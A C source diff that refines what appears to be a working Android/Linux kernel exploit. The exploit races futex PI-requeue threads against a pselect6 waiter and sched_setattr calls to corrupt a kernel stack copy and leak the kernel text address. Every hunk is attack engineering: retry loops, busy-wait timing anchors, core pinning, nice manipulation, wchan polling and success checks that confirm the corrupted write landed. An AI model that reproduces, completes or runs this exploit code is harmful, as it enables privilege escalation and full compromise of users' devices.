@@ -161,6 +161,7 @@ static atomic_int slide_route_done;
 static atomic_int slide_route_stop;
 #endif
 static atomic_int slide_waiter_tid;
+static atomic_int slide_owner_tid;
 static atomic_int slide_consume_calls;
 static atomic_int slide_consume_go;
 static atomic_int slide_consume_seen;
@@ -173,21 +174,51 @@ static atomic_int slide_consume_last_sched_errno;
 static atomic_int slide_consumer_ready;
 static atomic_int slide_stack_write_window;
 static atomic_int slide_pselect_write_window;
+#define SLIDE_SELECTED_FD_MAX 320
+#define SLIDE_KEEP_FD_MAX 8
+static int slide_selected_fds[SLIDE_SELECTED_FD_MAX];
+static int slide_selected_fd_count;
+static int slide_keep_fds[SLIDE_KEEP_FD_MAX];
+static int slide_keep_fd_count;
 #if defined(APP_S928_ROUTE_DIAG) && APP_S928_ROUTE_DIAG
 static atomic_int slide_pselect_last_ret;
 static atomic_int slide_pselect_last_errno;
 static atomic_uint_fast64_t slide_pselect_last_elapsed_usec;
 #endif
-#if (defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION) || \
-    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
 static atomic_uint_fast64_t slide_pselect_started_ns;
-#endif
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
 static int slide_pselect_production_stack;
 #endif
+static int slide_wait_task_in_futex(int tid, const char *tag, int timeout_usec);
 static int slide_route_nfds = PSELECT_ROUTE_NFDS;
 static int slide_route_syscall_pad;
 static uint64_t slide_route_fine_delay_ticks;
+/* probe32: wall-clock stage anchors for the physical oracle / fops route. */
+static uint64_t t_p0_oracle_entry_ns;
+static uint64_t t_p0_oracle_done_ns;
+static uint64_t t_probe32_now_us(void) {
+  return (uint64_t)gettime_ns() / 1000ULL;
+}
+/* probe33: read-back consumer CPU / affinity / nice / load at fire time. */
+static void probe33_cpu_state(int cpu_pre, char *out, size_t outlen) {
+  int cpu_post = sched_getcpu();
+  cpu_set_t mask;
+  CPU_ZERO(&mask);
+  int aff_ok = sched_getaffinity(0, sizeof(mask), &mask);
+  int nice = getpriority(PRIO_PROCESS, 0);
+  double l1 = 0, l5 = 0, l15 = 0;
+  FILE *f = fopen("/proc/loadavg", "r");
+  if (f) {
+    if (fscanf(f, "%lf %lf %lf", &l1, &l5, &l15) != 3) {
+      l1 = l5 = l15 = -1.0;
+    }
+    fclose(f);
+  }
+  snprintf(out, outlen,
+           "cpu_pre=%d cpu_post=%d aff=%s ncpu=%d nice=%d load=%.2f/%.2f/%.2f",
+           cpu_pre, cpu_post, aff_ok == 0 ? "ok" : "fail",
+           aff_ok == 0 ? CPU_COUNT(&mask) : -1, nice, l1, l5, l15);
+}
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
 int slide_p0_session_fresh;
 #endif
@@ -437,8 +468,10 @@ static int slide_tracefs_trigger_vfork(void) {
 }
 
 static int slide_tracefs_trigger_io(void) {
-  char path[96];
-  snprintf(path, sizeof(path), "/data/local/tmp/.rmg-trace-io-%d", getpid());
+  char path[512];
+  const char *base = getenv("CVE43499_TMPDIR");
+  if (!base || base[0] != '/') base = "/data/local/tmp";
+  snprintf(path, sizeof(path), "%s/.rmg-trace-io-%d", base, getpid());
   int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
   if (fd < 0) {
     pr_warning("slide tracefs trigger open failed errno=%d\n", errno);
@@ -694,10 +727,41 @@ static useconds_t slide_enter_delay_usec(void) {
 }
 
 static void slide_wait_before_consume(int sequence) {
-  if (sequence == 1) {
+  if (sequence >= 1) {
     useconds_t delay = slide_enter_delay_usec();
     if (delay) {
+#if defined(APP_CONSUMER_DEADLINE_SPIN) && APP_CONSUMER_DEADLINE_SPIN
+      /*
+       * Anchor the wait on the waiter's published pselect entry stamp and
+       * busy-wait the whole delay.  A plain usleep() on the nice-19 consumer
+       * can overshoot by 3-5x when every other core is busy, which blows the
+       * 150ms trigger age guard before the punch is ever issued.
+       */
+      uint64_t started_ns = 0;
+      uint64_t entry_deadline_ns = gettime_ns() + 200ULL * 1000ULL * 1000ULL;
+      while (gettime_ns() < entry_deadline_ns) {
+        started_ns = atomic_load(&slide_pselect_started_ns);
+        if (started_ns != 0) {
+          break;
+        }
+        if (atomic_load(&slide_consume_stop)) {
+          return;
+        }
+        __asm__ volatile("yield" ::: "memory");
+      }
+      if (started_ns == 0) {
+        return;
+      }
+      uint64_t fire_ns = started_ns + (uint64_t)delay * 1000ULL;
+      while (!atomic_load(&slide_consume_stop)) {
+        if (gettime_ns() >= fire_ns) {
+          break;
+        }
+        __asm__ volatile("yield" ::: "memory");
+      }
+#else
       usleep(delay);
+#endif
     }
   }
 }
@@ -823,7 +887,15 @@ int slide_pselect_words_per_set(void) {
 }
 
 int slide_pselect_global_word(int waiter_word) {
-  return SLIDE_PSELECT_WORD_SHIFT + waiter_word;
+  int shift = SLIDE_PSELECT_WORD_SHIFT;
+  const char *env_shift = getenv("SLIDE_EXP_SHIFT");
+  if (env_shift && *env_shift) {
+    int v = atoi(env_shift);
+    if (v >= 0 && v <= 12) {
+      shift = v;
+    }
+  }
+  return shift + waiter_word;
 }
 
 int slide_pselect_put_global_word(
@@ -1024,11 +1096,38 @@ RMG_RACE_INLINE void prepare_slide_pselect_fdsets(
 
 RMG_RACE_INLINE void open_slide_selected_fds(
     fd_set *in, fd_set *out, fd_set *ex, int read_fd) {
+  slide_selected_fd_count = 0;
   for (int fd = 0; fd < slide_route_nfds; fd++) {
     if (FD_ISSET(fd, in) || FD_ISSET(fd, out) || FD_ISSET(fd, ex)) {
       dup2(read_fd, fd);
+      if (slide_selected_fd_count < SLIDE_SELECTED_FD_MAX) {
+        slide_selected_fds[slide_selected_fd_count++] = fd;
+      }
     }
   }
+}
+
+RMG_RACE_INLINE int slide_fd_is_keep(int fd) {
+  for (int i = 0; i < slide_keep_fd_count; i++) {
+    if (slide_keep_fds[i] == fd) {
+      return 1;
+    }
+  }
+  return 0;
+}
+
+RMG_RACE_INLINE int slide_close_selected_fds(void) {
+  int closed = 0;
+  for (int i = 0; i < slide_selected_fd_count; i++) {
+    int fd = slide_selected_fds[i];
+    if (fd <= 2 || slide_fd_is_keep(fd)) {
+      continue;
+    }
+    if (close(fd) == 0) {
+      closed++;
+    }
+  }
+  return closed;
 }
 #endif
 
@@ -1115,10 +1214,26 @@ RMG_RACE_INLINE void slide_pselect_stack_copy(void) {
   fd_set in;
   fd_set out;
   fd_set ex;
+  slide_keep_fd_count = 0;
+  slide_keep_fds[slide_keep_fd_count++] = pipefd[0];
+  slide_keep_fds[slide_keep_fd_count++] = pipefd[1];
+  if (block_fd >= 0 && block_fd < SLIDE_KEEP_FD_MAX) {
+    slide_keep_fds[slide_keep_fd_count++] = block_fd;
+  }
   prepare_slide_pselect_fdsets(&in, &out, &ex);
   open_slide_selected_fds(&in, &out, &ex, high_read);
-
-  slide_reset_consume_state();
+  {
+    int diag_in = 0, diag_out = 0, diag_ex = 0;
+    for (int fd = 0; fd < slide_route_nfds; fd++) {
+      if (FD_ISSET(fd, &in)) diag_in++;
+      if (FD_ISSET(fd, &out)) diag_out++;
+      if (FD_ISSET(fd, &ex)) diag_ex++;
+    }
+    pr_info("probe32 pselect diag nfds=%d in=%d out=%d ex=%d "
+            "block_fd=%d high_read=%d pipe_writer_fd=%d\n",
+            slide_route_nfds, diag_in, diag_out, diag_ex,
+            block_fd, high_read, pipefd[1]);
+  }
 
   struct timespec timeout = {
 #ifdef SLIDE_PSELECT_TIMEOUT_NSEC
@@ -1130,84 +1245,141 @@ RMG_RACE_INLINE void slide_pselect_stack_copy(void) {
 #endif
   };
   struct timespec *timeoutp = &timeout;
+  int final_mutated = 0;
+
+#ifndef SLIDE_PSELECT_RETRIES
+#define SLIDE_PSELECT_RETRIES 1
+#endif
+  for (int attempt = 0; attempt < SLIDE_PSELECT_RETRIES; attempt++) {
+    prepare_slide_pselect_fdsets(&in, &out, &ex);
+    open_slide_selected_fds(&in, &out, &ex, high_read);
+    timeout.tv_sec = 0;
+#ifdef SLIDE_PSELECT_TIMEOUT_NSEC
+    timeout.tv_nsec = SLIDE_PSELECT_TIMEOUT_NSEC;
+#else
+    timeout.tv_sec = PSELECT_TIMEOUT_SEC;
+    timeout.tv_nsec = 0;
+#endif
+    slide_reset_consume_state();
+    atomic_store(&slide_consume_calls, attempt);
+    int seq = attempt + 1;
+    size_t pselect_started = gettime_ns();
+    atomic_store(&slide_pselect_started_ns, pselect_started);
+    for (int index = 0; index < slide_route_syscall_pad; index++) {
+      syscall(SYS_gettid);
+    }
+    fd_set in_pre = in;
+    fd_set out_pre = out;
+    fd_set ex_pre = ex;
+    atomic_store(&slide_consume_go, seq);
+    errno = 0;
+    int ret = (int)syscall(SYS_pselect6, slide_route_nfds,
+                           &in, &out, &ex, timeoutp, NULL);
+    int saved_errno = errno;
+    int diffs = 0;
+    {
+      int wps = slide_pselect_words_per_set();
+      for (int w = 0; w < wps; w++) {
+        uint64_t post = slide_fdset_get_word(&in, w);
+        uint64_t pre = slide_fdset_get_word(&in_pre, w);
+        if (post != pre) {
+          diffs++;
+          pr_info("probe43 pselect diff set=in word=%d pre=%016llx post=%016llx\n",
+                  w, (unsigned long long)pre, (unsigned long long)post);
+        }
+      }
+      for (int w = 0; w < wps; w++) {
+        uint64_t post = slide_fdset_get_word(&out, w);
+        uint64_t pre = slide_fdset_get_word(&out_pre, w);
+        if (post != pre) {
+          diffs++;
+          pr_info("probe43 pselect diff set=out word=%d pre=%016llx post=%016llx\n",
+                  w, (unsigned long long)pre, (unsigned long long)post);
+        }
+      }
+      for (int w = 0; w < wps; w++) {
+        uint64_t post = slide_fdset_get_word(&ex, w);
+        uint64_t pre = slide_fdset_get_word(&ex_pre, w);
+        if (post != pre) {
+          diffs++;
+          pr_info("probe43 pselect diff set=ex word=%d pre=%016llx post=%016llx\n",
+                  w, (unsigned long long)pre, (unsigned long long)post);
+        }
+      }
+      pr_info("probe43 pselect diff total=%d wps=%d ret=%d errno=%d\n",
+              diffs, wps, ret, saved_errno);
+    }
+    size_t pselect_elapsed_usec =
+        (gettime_ns() - pselect_started) / 1000ULL;
+#if defined(APP_S928_ROUTE_DIAG) && APP_S928_ROUTE_DIAG
+    atomic_store(&slide_pselect_last_ret, ret);
+    atomic_store(&slide_pselect_last_errno, saved_errno);
+    atomic_store(&slide_pselect_last_elapsed_usec, pselect_elapsed_usec);
+#endif
+    atomic_store(&slide_consume_go, 0);
+
+    if (atomic_load(&slide_consume_enter_sched) != 0 &&
+        !atomic_load(&slide_consume_stop)) {
+      size_t consume_deadline = gettime_ns() + 200000000ULL;
+      while (!atomic_load(&slide_consume_stop) &&
+             gettime_ns() < consume_deadline) {
+        usleep(1000);
+      }
+    }
 
 #if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
-  atomic_store(&slide_consume_go, 1);
-  /*
-   * The reference waiter publishes the route sequence and then enters
-   * pselect without waiting for the consumer's acknowledgement.  The
-   * consumer observes this sequence first and waits for the timestamp below.
-   */
+    (void)saved_errno;
+    (void)pselect_elapsed_usec;
+#elif defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
+    pr_info("slide pselect returned nfds=%d pad=%d prod_stack=%d "
+            "ret=%d errno=%d "
+            "elapsed_usec=%zu "
+            "ready=%d seen=%d entered=%d calls=%d sched_ok=%d "
+            "last_sched_ret=%d last_sched_errno=%d\n",
+            slide_route_nfds, slide_route_syscall_pad,
+            slide_pselect_production_stack, ret, saved_errno,
+            pselect_elapsed_usec,
+            atomic_load(&slide_consumer_ready),
+            atomic_load(&slide_consume_seen),
+            atomic_load(&slide_consume_enter_sched),
+            atomic_load(&slide_consume_calls),
+            atomic_load(&slide_consume_sched_ok),
+            atomic_load(&slide_consume_last_sched_ret),
+            atomic_load(&slide_consume_last_sched_errno));
+#else
+    pr_info("slide pselect returned nfds=%d pad=%d ret=%d errno=%d "
+            "elapsed_usec=%zu "
+            "ready=%d seen=%d entered=%d calls=%d sched_ok=%d "
+            "last_sched_ret=%d last_sched_errno=%d\n",
+            slide_route_nfds, slide_route_syscall_pad, ret, saved_errno,
+            pselect_elapsed_usec,
+            atomic_load(&slide_consumer_ready),
+            atomic_load(&slide_consume_seen),
+            atomic_load(&slide_consume_enter_sched),
+            atomic_load(&slide_consume_calls),
+            atomic_load(&slide_consume_sched_ok),
+            atomic_load(&slide_consume_last_sched_ret),
+            atomic_load(&slide_consume_last_sched_errno));
 #endif
-  size_t pselect_started = gettime_ns();
-#if (defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION) || \
-    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
-  atomic_store(&slide_pselect_started_ns, pselect_started);
-#endif
-  for (int index = 0; index < slide_route_syscall_pad; index++) {
-    syscall(SYS_gettid);
-  }
-#if !(defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
-  atomic_store(&slide_consume_go, 1);
-#endif
-  errno = 0;
-  int ret = (int)syscall(SYS_pselect6, slide_route_nfds,
-                         &in, &out, &ex, timeoutp, NULL);
-  int saved_errno = errno;
-  size_t pselect_elapsed_usec =
-      (gettime_ns() - pselect_started) / 1000ULL;
-#if defined(APP_S928_ROUTE_DIAG) && APP_S928_ROUTE_DIAG
-  atomic_store(&slide_pselect_last_ret, ret);
-  atomic_store(&slide_pselect_last_errno, saved_errno);
-  atomic_store(&slide_pselect_last_elapsed_usec, pselect_elapsed_usec);
-#endif
-  atomic_store(&slide_consume_go, 0);
-
-  if (atomic_load(&slide_consume_enter_sched) != 0 &&
-      !atomic_load(&slide_consume_stop)) {
-    size_t consume_deadline = gettime_ns() + 200000000ULL;
-    while (!atomic_load(&slide_consume_stop) &&
-           gettime_ns() < consume_deadline) {
-      usleep(1000);
+    {
+      int mutated = diffs > 0;
+      int sched_ok = atomic_load(&slide_consume_sched_ok);
+      pr_info("probe43 pselect visibility ret=%d mutated=%d sched_ok=%d\n",
+              ret, mutated, sched_ok);
+      pr_info("probe43 pselect retry attempt=%d/%d mutated=%d sched_ok=%d\n",
+              attempt + 1, SLIDE_PSELECT_RETRIES, mutated, sched_ok);
+      if (mutated && ret > 0 && sched_ok > 0) {
+        final_mutated = 1;
+        atomic_store(&slide_stack_write_window, 1);
+        break;
+      }
+      atomic_store(&slide_stack_write_window, 0);
     }
   }
-
-#if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
-  (void)saved_errno;
-  (void)pselect_elapsed_usec;
-#elif defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
-  pr_info("slide pselect returned nfds=%d pad=%d prod_stack=%d "
-          "ret=%d errno=%d "
-          "elapsed_usec=%zu "
-          "ready=%d seen=%d entered=%d calls=%d sched_ok=%d "
-          "last_sched_ret=%d last_sched_errno=%d\n",
-          slide_route_nfds, slide_route_syscall_pad,
-          slide_pselect_production_stack, ret, saved_errno,
-          pselect_elapsed_usec,
-          atomic_load(&slide_consumer_ready),
-          atomic_load(&slide_consume_seen),
-          atomic_load(&slide_consume_enter_sched),
-          atomic_load(&slide_consume_calls),
-          atomic_load(&slide_consume_sched_ok),
-          atomic_load(&slide_consume_last_sched_ret),
-          atomic_load(&slide_consume_last_sched_errno));
-#else
-  pr_info("slide pselect returned nfds=%d pad=%d ret=%d errno=%d "
-          "elapsed_usec=%zu "
-          "ready=%d seen=%d entered=%d calls=%d sched_ok=%d "
-          "last_sched_ret=%d last_sched_errno=%d\n",
-          slide_route_nfds, slide_route_syscall_pad, ret, saved_errno,
-          pselect_elapsed_usec,
-          atomic_load(&slide_consumer_ready),
-          atomic_load(&slide_consume_seen),
-          atomic_load(&slide_consume_enter_sched),
-          atomic_load(&slide_consume_calls),
-          atomic_load(&slide_consume_sched_ok),
-          atomic_load(&slide_consume_last_sched_ret),
-          atomic_load(&slide_consume_last_sched_errno));
-#endif
-  atomic_store(&slide_stack_write_window,
-               ret > 0 && atomic_load(&slide_consume_sched_ok) > 0);
+  if (!final_mutated) {
+    atomic_store(&slide_stack_write_window, 0);
+  }
+  atomic_store(&slide_consume_go, 0);
 
   close(high_read);
   if (block_fd != pipefd[0]) {
@@ -1631,6 +1803,25 @@ static int slide_task_blocked_in_pselect(int tid, char *wchan, size_t size) {
   return strncmp(wchan, "do_select", strlen("do_select")) == 0;
 }
 
+static int slide_wait_task_in_futex(int tid, const char *tag, int timeout_usec) {
+  if (tid <= 0) return 0;
+  char wchan[64];
+  int elapsed = 0;
+  for (;;) {
+    wchan[0] = 0;
+    if (slide_read_task_wchan(tid, wchan, sizeof(wchan)) &&
+        strstr(wchan, "futex") != NULL) {
+      return 1;
+    }
+    if (elapsed >= timeout_usec) break;
+    usleep(100);
+    elapsed += 100;
+  }
+  pr_info("slide arm-wait %s tid=%d failed elapsed_usec=%d wchan=%s\n",
+          tag, tid, elapsed, wchan[0] ? wchan : "<empty>");
+  return 0;
+}
+
 static int slide_wait_for_pselect_blocked(int tid, size_t timeout_usec,
                                           int confirmations,
                                           size_t *elapsed_usec,
@@ -1659,6 +1850,20 @@ static int slide_wait_for_pselect_blocked(int tid, size_t timeout_usec,
 }
 #endif
 
+
+static unsigned long long slide_read_task_schedstat_cpu_ns(int tid) {
+  char path[64];
+  char buf[128];
+  snprintf(path, sizeof(path), "/proc/self/task/%d/schedstat", tid);
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  if (fd < 0) return 0;
+  ssize_t n = read(fd, buf, sizeof(buf) - 1);
+  close(fd);
+  if (n <= 0) return 0;
+  buf[n] = 0;
+  return strtoull(buf, NULL, 10);
+}
+
 void *slide_consumer_thread(void *arg __attribute__((unused))) {
 #if !(defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
   disable_rseq_for_thread();
@@ -1672,9 +1877,6 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     int seq = atomic_load(&slide_consume_go);
     if (seq == 0 || seq == seen) {
       __asm__ volatile("yield" ::: "memory");
-      if (atomic_load(&slide_consume_stop)) {
-        return NULL;
-      }
       continue;
     }
 
@@ -1694,10 +1896,14 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     size_t ready_elapsed_usec = 0;
     size_t guard_elapsed_usec = 0;
     uint64_t pselect_age_usec = 0;
+    uint64_t age_at_ready_usec = 0;
+    uint64_t sleep_after_ready_usec = 0;
     char ready_wchan[64] = "<not-read>";
     char guard_wchan[64] = "<not-read>";
+    char probe33_state[128] = "<na>";
+    int probe33_cpu_pre = -1;
 #endif
-    if (seq == 1) {
+    {
 #if defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL
       ready_ok = slide_wait_for_pselect_blocked(
           tid, SLIDE_PSELECT_READY_TIMEOUT_USEC,
@@ -1708,22 +1914,40 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
                 "trigger skipped\n",
                 tid, ready_elapsed_usec, ready_wchan);
         atomic_store(&slide_consume_stop, 1);
-        return NULL;
+        continue;
       }
 #endif
+      uint64_t t_ready_ns = gettime_ns();
+      probe33_cpu_pre = sched_getcpu();
+      uint64_t t_ready_started = atomic_load(&slide_pselect_started_ns);
+      age_at_ready_usec =
+          t_ready_started ? (t_ready_ns - t_ready_started) / 1000ULL : UINT64_MAX;
       slide_wait_before_consume(seq);
+      sleep_after_ready_usec = (gettime_ns() - t_ready_ns) / 1000ULL;
+      probe33_cpu_state(probe33_cpu_pre, probe33_state, sizeof(probe33_state));
 #if defined(APP_PSELECT_TRIGGER_MAX_AGE_USEC)
       uint64_t pselect_started_ns = atomic_load(&slide_pselect_started_ns);
+      uint64_t age_limit_usec = APP_PSELECT_TRIGGER_MAX_AGE_USEC;
+#if defined(SLIDE_GUARD_PSELECT_SYSCALL) && SLIDE_GUARD_PSELECT_SYSCALL && \
+    defined(APP_PSELECT_TRIGGER_MAX_AGE_RELAXED_USEC)
+      /* The recheck below proves the waiter is still parked in do_select, so a
+       * late wake-up no longer means the stack window closed - it only means
+       * the scheduler was slow.  Widen the bound to just under the pselect
+       * timeout instead of wasting the attempt. */
+      age_limit_usec = APP_PSELECT_TRIGGER_MAX_AGE_RELAXED_USEC;
+#endif
       pselect_age_usec = pselect_started_ns
           ? (gettime_ns() - pselect_started_ns) / 1000ULL
           : UINT64_MAX;
-      if (pselect_age_usec > APP_PSELECT_TRIGGER_MAX_AGE_USEC) {
-        pr_info("slide pselect age guard=0 tid=%d age_usec=%llu max=%d; "
-                "trigger skipped\n",
+      if (pselect_age_usec > age_limit_usec) {
+        pr_info("slide pselect age guard=0 tid=%d age_usec=%llu "
+                "age_ready=%llu sleep=%llu max=%llu [%s]; trigger skipped\n",
                 tid, (unsigned long long)pselect_age_usec,
-                APP_PSELECT_TRIGGER_MAX_AGE_USEC);
+                (unsigned long long)age_at_ready_usec,
+                (unsigned long long)sleep_after_ready_usec,
+                (unsigned long long)age_limit_usec, probe33_state);
         atomic_store(&slide_consume_stop, 1);
-        return NULL;
+        continue;
       }
 #endif
 #if defined(SLIDE_GUARD_PSELECT_SYSCALL) && SLIDE_GUARD_PSELECT_SYSCALL
@@ -1736,7 +1960,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
                 "wchan=%s; trigger skipped\n",
                 tid, guard_elapsed_usec, guard_wchan);
         atomic_store(&slide_consume_stop, 1);
-        return NULL;
+        continue;
       }
 #endif
 #if defined(APP_PSELECT_POST_GUARD_AGE_CHECK) && \
@@ -1746,13 +1970,13 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       pselect_age_usec = pselect_started_ns
           ? (gettime_ns() - pselect_started_ns) / 1000ULL
           : UINT64_MAX;
-      if (pselect_age_usec > APP_PSELECT_TRIGGER_MAX_AGE_USEC) {
+      if (pselect_age_usec > age_limit_usec) {
         pr_info("slide pselect post-guard age=0 tid=%d age_usec=%llu "
-                "max=%d; trigger skipped\n",
+                "max=%llu; trigger skipped\n",
                 tid, (unsigned long long)pselect_age_usec,
-                APP_PSELECT_TRIGGER_MAX_AGE_USEC);
+                (unsigned long long)age_limit_usec);
         atomic_store(&slide_consume_stop, 1);
-        return NULL;
+        continue;
       }
 #endif
     }
@@ -1792,7 +2016,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     int tid = atomic_load(&slide_waiter_tid);
 #endif
 
-    if (seq == 1) {
+    if (1) {
       slide_apply_route_fine_delay();
     }
 
@@ -1801,14 +2025,31 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     atomic_store(&slide_consume_enter_sched, entered);
     atomic_store(&slide_consume_calls, calls + 1);
     *errno_ptr = 0;
+    int self_tid = (int)syscall(SYS_gettid);
+    unsigned long long cpu_ns0 = slide_read_task_schedstat_cpu_ns(self_tid);
+    uint64_t sched_t0 = gettime_ns();
     long ret = sched_setattr_tid(tid, (calls % 19) + 1);
     int saved_errno = *errno_ptr;
+    uint64_t sched_t1 = gettime_ns();
+    unsigned long long cpu_ns1 = slide_read_task_schedstat_cpu_ns(self_tid);
+    if (seq == 1) {
+      int closed = slide_close_selected_fds();
+      pr_info("probe43 pselect close_selected_fds=%d/%d\n",
+              closed, slide_selected_fd_count);
+    }
+    pr_info("probe43 sched_setattr tid=%d nice=%d ret=%ld errno=%d dur_us=%llu cpu_us=%llu seq=%d\n",
+            tid, (calls % 19) + 1, ret, saved_errno,
+            (unsigned long long)((sched_t1 - sched_t0) / 1000ULL),
+            (unsigned long long)((cpu_ns1 - cpu_ns0) / 1000ULL), seq);
 #if defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL
     pr_info("slide pselect blocked ready=%d ready_usec=%zu ready_wchan=%s "
-            "guard=%d guard_usec=%zu guard_wchan=%s age_usec=%llu tid=%d\n",
+            "guard=%d guard_usec=%zu guard_wchan=%s age_usec=%llu "
+            "age_ready=%llu sleep=%llu tid=%d [%s]\n",
             ready_ok, ready_elapsed_usec, ready_wchan,
             guard_ok, guard_elapsed_usec, guard_wchan,
-            (unsigned long long)pselect_age_usec, tid);
+            (unsigned long long)pselect_age_usec,
+            (unsigned long long)age_at_ready_usec,
+            (unsigned long long)sleep_after_ready_usec, tid, probe33_state);
 #endif
     atomic_store(&slide_consume_last_sched_ret, (int)ret);
     atomic_store(&slide_consume_last_sched_errno, saved_errno);
@@ -1817,22 +2058,21 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       atomic_store(&slide_consume_sched_ok, sched_ok);
     }
     atomic_store(&slide_consume_stop, 1);
-    while (atomic_load(&slide_consume_go)) {
+    while (atomic_load(&slide_consume_go) == seq) {
       __asm__ volatile("yield" ::: "memory");
     }
-    return NULL;
+    continue;
   }
 }
 
 void *slide_waiter_thread(void *arg __attribute__((unused))) {
 #ifdef SLIDE_WAITER_CORE
   pin_to_core(SLIDE_WAITER_CORE);
+#else
+  pin_to_core(CORE);
 #endif
   int tid = (int)SYSCHK(syscall(SYS_gettid));
   atomic_store(&slide_waiter_tid, tid);
-#if defined(SLIDE_WAITER_CORE)
-  pin_to_core(SLIDE_WAITER_CORE);
-#endif
 
   if (futex_op(&slide_f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0) != 0) {
     pr_error("slide waiter lock chain errno=%d\n", errno);
@@ -1913,6 +2153,15 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
 }
 
 void *slide_owner_thread(void *arg __attribute__((unused))) {
+  pin_to_core(CORE);
+  {
+    int otid = (int)syscall(SYS_gettid);
+    atomic_store(&slide_owner_tid, otid);
+    int old_nice = getpriority(PRIO_PROCESS, otid);
+    int set_ret = setpriority(PRIO_PROCESS, otid, 19);
+    pr_info("slide owner nice old=%d new=%d set_ret=%d errno=%d tid=%d\n",
+            old_nice, getpriority(PRIO_PROCESS, otid), set_ret, errno, otid);
+  }
   if (futex_op(&slide_f_pi_target, FUTEX_LOCK_PI, 0, NULL, NULL, 0) != 0) {
     pr_error("slide owner lock target errno=%d\n", errno);
     return NULL;
@@ -2033,8 +2282,14 @@ uint64_t slide_child_leak_stext(void) {
           atomic_load(&slide_waiter_waiting),
           atomic_load(&slide_owner_started),
           atomic_load(&slide_consumer_ready), slide_p0_offset);
-  if (SLIDE_REQUEUE_ARM_USEC) {
-    usleep(SLIDE_REQUEUE_ARM_USEC);
+  {
+#if defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL
+    int wtid = atomic_load(&slide_waiter_tid);
+    int otid = atomic_load(&slide_owner_tid);
+    slide_wait_task_in_futex(wtid, "waiter", 30000);
+    slide_wait_task_in_futex(otid, "owner", 30000);
+#endif
+    if (SLIDE_REQUEUE_ARM_USEC) usleep(SLIDE_REQUEUE_ARM_USEC);
   }
 
   long requeue_ret = 0;
@@ -2089,8 +2344,14 @@ static int slide_child_trigger_write(void) {
          !atomic_load(&slide_consumer_ready)) {
     usleep(1000);
   }
-  if (SLIDE_REQUEUE_ARM_USEC) {
-    usleep(SLIDE_REQUEUE_ARM_USEC);
+  {
+#if defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL
+    int wtid = atomic_load(&slide_waiter_tid);
+    int otid = atomic_load(&slide_owner_tid);
+    slide_wait_task_in_futex(wtid, "waiter", 30000);
+    slide_wait_task_in_futex(otid, "owner", 30000);
+#endif
+    if (SLIDE_REQUEUE_ARM_USEC) usleep(SLIDE_REQUEUE_ARM_USEC);
   }
   pr_info("slide pi stage=cmp-enter waiter_tid=%d\n",
           atomic_load(&slide_waiter_tid));
@@ -2157,7 +2418,14 @@ static int slide_child_trigger_write(void) {
   int write_window = atomic_load(&slide_stack_write_window) != 0;
   pr_info("slide downstream verification armed sched_ok=%d write_window=%d\n",
           sched_ok, write_window);
+#if defined(APP_ACCEPT_REQUIRE_WINDOW) && APP_ACCEPT_REQUIRE_WINDOW
+  /* sched_ok only says the punch was delivered; write_window says pselect came
+   * back with the corrupted stack copy.  Without the window the write did not
+   * land, so treat it as a failed attempt and let the slot retry. */
+  return atomic_load(&slide_waiter_ok) != 0 && sched_ok && write_window;
+#else
   return atomic_load(&slide_waiter_ok) != 0 && sched_ok;
+#endif
 #else
   return atomic_load(&slide_waiter_ok) != 0 &&
          atomic_load(&slide_stack_write_window) != 0;
@@ -2220,9 +2488,24 @@ static int slide_trigger_physical_slot(size_t slot) {
     char delay_arg[16];
     slide_route_nfds = PSELECT_ROUTE_NFDS;
     slide_route_syscall_pad = 0;
+    if (getenv("SLIDE_EXP_SWEEP")) {
+      char shift_arg[16];
+      int sweep_shift = (int)(((size_t)(attempt - 1) / 4) % 5);
+      snprintf(shift_arg, sizeof(shift_arg), "%d", sweep_shift);
+      SYSCHK(setenv("SLIDE_EXP_SHIFT", shift_arg, 1));
+      pr_info("slide shift sweep attempt=%d shift=%d\n", attempt, sweep_shift);
+    }
     snprintf(delay_arg, sizeof(delay_arg), "%d", delay);
     SYSCHK(setenv("SLIDE_ENTER_DELAY_USEC", delay_arg, 1));
-    if (slide_trigger_physical_state()) {
+    uint64_t t_slot_attempt_us = t_probe32_now_us();
+    int slot_ok = slide_trigger_physical_state();
+    pr_info("probe32 stage=phys-slot slot=%zu attempt=%d/%d delay=%d "
+            "result=%d dur_us=%llu since_oracle_us=%llu\n",
+            slot, attempt, attempts, delay, slot_ok,
+            (unsigned long long)(t_probe32_now_us() - t_slot_attempt_us),
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
+    if (slot_ok) {
